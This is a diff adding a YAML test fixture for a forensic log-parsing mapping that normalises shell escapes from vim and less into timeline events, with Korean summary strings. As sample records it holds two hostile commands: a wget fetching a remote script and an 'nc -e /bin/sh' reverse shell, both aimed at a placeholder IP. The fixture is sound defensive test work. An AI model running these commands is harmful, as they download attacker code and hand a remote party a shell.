@@ -1,0 +1,54 @@
+mapping: mappings/editor_history/shell_escape.yaml
+artifact: editor_history
+cases:
+- name: vim :!
+  record:
+    kind: shell_escape
+    command: wget http://203.0.113.9/x.sh
+    ts: 1666430500
+    program: vim
+    user: root
+  expect:
+    host: null
+    channel: ''
+    event_code: shell_escape
+    lane: process
+    event_type: shell_command
+    columns:
+      actor_account: root
+      command_line: wget http://203.0.113.9/x.sh
+      event_code: shell_escape
+      event_type: shell_command
+    attrs:
+      program: vim
+      message: wget http://203.0.113.9/x.sh
+    summary: 'vim 안에서 셸 명령 계정 root: wget http://203.0.113.9/x.sh'
+    times:
+    - - ts
+      - executed
+      - 1666430500
+      - epoch
+    issues: []
+- name: less !
+  record:
+    kind: shell_escape
+    command: nc -e /bin/sh 203.0.113.9 4444
+    program: less
+    user: bob
+  expect:
+    host: null
+    channel: ''
+    event_code: shell_escape
+    lane: process
+    event_type: shell_command
+    columns:
+      actor_account: bob
+      command_line: nc -e /bin/sh 203.0.113.9 4444
+      event_code: shell_escape
+      event_type: shell_command
+    attrs:
+      program: less
+      message: nc -e /bin/sh 203.0.113.9 4444
+    summary: 'less 안에서 셸 명령 계정 bob: nc -e /bin/sh 203.0.113.9 4444'
+    times: []
+    issues: []
